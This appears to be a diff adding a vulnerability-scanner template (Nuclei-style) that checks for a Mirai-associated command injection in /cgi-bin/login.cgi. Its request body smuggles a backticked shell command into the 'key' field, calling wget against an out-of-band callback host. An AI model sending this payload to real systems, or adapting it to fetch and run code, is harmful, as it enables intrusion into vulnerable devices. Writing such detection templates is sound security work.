@@ -1,0 +1,28 @@
+id: mirai-unknown-rce
+info:
+  name: Mirai - Remote Command Injection
+  severity: critical
+  tags:
+  - mirai
+  - rce
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'POST /cgi-bin/login.cgi HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    key='';`wget http://{{interactsh-url}}`;#
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
